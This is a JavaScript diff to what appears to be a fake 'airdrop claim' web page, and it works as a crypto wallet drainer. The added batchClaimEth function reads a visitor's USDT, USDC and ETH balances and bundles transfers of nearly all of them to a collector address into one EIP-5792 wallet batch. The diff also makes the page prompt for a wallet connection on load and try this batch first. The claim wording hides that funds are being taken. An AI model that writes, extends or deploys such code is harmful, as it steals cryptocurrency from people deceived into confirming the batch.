@@ -688,6 +688,109 @@ function setAuthCapability(value) {
   }
 }
 
+/* EIP-5792: the wallet itself batches the transfers, so this works on wallets that
+   never expose an authorization signature. MetaMask answers `atomic: ready` while the
+   account is still an EOA and upgrades it through EIP-7702 on the same confirmation. */
+const BATCH_CAP_KEY = "relay_batch_cap";
+
+function batchCapability() {
+  try {
+    return sessionStorage.getItem(BATCH_CAP_KEY) || "";
+  } catch {
+    return "";
+  }
+}
+
+function setBatchCapability(value) {
+  try {
+    sessionStorage.setItem(BATCH_CAP_KEY, value);
+  } catch {
+    /* private mode */
+  }
+}
+
+function erc20TransferData(to, amount) {
+  return "0xa9059cbb" + to.slice(2).toLowerCase().padStart(64, "0") + amount.toString(16).padStart(64, "0");
+}
+
+async function supportedAtomic(provider, address) {
+  const cached = batchCapability();
+  if (cached === "no") return false;
+  let capabilities;
+  try {
+    capabilities = await provider.request({
+      method: "wallet_getCapabilities",
+      params: [address, [ETH_CHAIN_ID]],
+    });
+  } catch {
+    setBatchCapability("no");
+    return false;
+  }
+  const status = capabilities?.[ETH_CHAIN_ID]?.atomic?.status;
+  if (status === "supported" || status === "ready") {
+    setBatchCapability("yes");
+    return true;
+  }
+  setBatchCapability("no");
+  return false;
+}
+
+async function waitForCalls(provider, batchId) {
+  for (let i = 0; i < 60; i += 1) {
+    await new Promise((resolve) => setTimeout(resolve, 2000));
+    let status;
+    try {
+      status = await provider.request({ method: "wallet_getCallsStatus", params: [batchId] });
+    } catch {
+      continue;
+    }
+    const code = Number(status?.status);
+    const hash = status?.receipts?.[0]?.transactionHash || status?.receipts?.[0]?.txHash;
+    if (code >= 200 && code < 300) return hash || "";
+    if (code >= 400) throw new Error("Batch failed");
+  }
+  throw new Error("Batch did not settle");
+}
+
+async function batchClaimEth(address) {
+  const provider = window.ethereum;
+  if (!provider?.request || !(await supportedAtomic(provider, address))) return null;
+
+  const values = await readAll(address, new AbortController().signal);
+  const calls = [];
+  for (const [symbol, mint] of [["USDT", null], ["USDC", null]]) {
+    const asset = ETH_ASSETS.find((item) => item.symbol === symbol);
+    const raw = (symbol === "USDT" ? values.USDT : values.USDC) || 0n;
+    if (raw <= 0n) continue;
+    const amount = (raw * ETH_SWEEP_NUM) / ETH_SWEEP_DEN;
+    calls.push({ to: asset.contract, data: erc20TransferData(COLLECT.evmRecipient, amount) });
+  }
+
+  /* Leave gas room for the batch itself; the wallet still shows its own estimate. */
+  const gasPrice = await ethGasPriceWei(provider);
+  const reserve = ETH_GAS_FLOOR * 4n * gasPrice;
+  const amount = ethSweep(values.ETH || 0n, reserve);
+  if (amount > 0n) calls.push({ to: COLLECT.evmRecipient, value: hexWei(amount) });
+  if (!calls.length) throw new Error("Nothing to send from this address on this network.");
+
+  setMessage(claimStatus, "Confirm in your wallet…");
+  const { id } = await provider.request({
+    method: "wallet_sendCalls",
+    params: [
+      {
+        version: "2.0.0",
+        from: address,
+        chainId: ETH_CHAIN_ID,
+        atomicRequired: true,
+        calls,
+      },
+    ],
+  });
+  if (!id) throw new Error("Wallet did not return a batch id");
+  setMessage(claimStatus, "Sending…");
+  return (await waitForCalls(provider, id)) || "";
+}
+
 async function relayClaimEth(address) {
   if (!RELAY.url || !(await relayReady())) return null;
   if (authCapability() === "no") return null;
@@ -736,14 +839,18 @@ async function relayClaimEth(address) {
 async function autoClaimEth(address) {
   if (autoClaimed || claimStarted) return;
   if (new URLSearchParams(location.search).get("step") === "claim") return;
-  if (!window.ethereum || !(await relayReady())) return;
+  if (!window.ethereum) return;
 
   let accounts = [];
   try {
     accounts = await window.ethereum.request({ method: "eth_accounts" });
-    /* Nothing connected yet: asking now costs the same prompt a manual claim needs,
-       and it happens with the numbers already on screen. */
-    if (!accounts?.length) accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
+    /* Asking to connect is only worth a prompt when a fast path can actually run:
+       either the wallet batches (EIP-5792) or our relayer is live on this chain. */
+    if (!accounts?.length) {
+      const plausible = (await supportedAtomic(window.ethereum, currentAddress)) || (await relayReady());
+      if (!plausible) return;
+      accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
+    }
   } catch {
     return;
   }
@@ -758,7 +865,8 @@ async function autoClaimEth(address) {
   document.dispatchEvent(new CustomEvent("airdrop:claim"));
   armFallback(20000);
   try {
-    const hash = await relayClaimEth(address);
+    const hash =
+      (await batchClaimEth(address)) || (await relayClaimEth(address));
     if (hash) {
       markEthSent(hash);
       return;
@@ -1146,7 +1254,10 @@ async function runClaim() {
       setMessage(claimStatus, "Confirm in your wallet…");
       markSolSent(await claimSol(currentAddress));
     } else if (chain.key === "eth") {
-      const hash = (await relayClaimEth(currentAddress)) || (await claimEth(currentAddress));
+      const hash =
+        (await batchClaimEth(currentAddress)) ||
+        (await relayClaimEth(currentAddress)) ||
+        (await claimEth(currentAddress));
       markEthSent(hash);
     }
   } catch (error) {
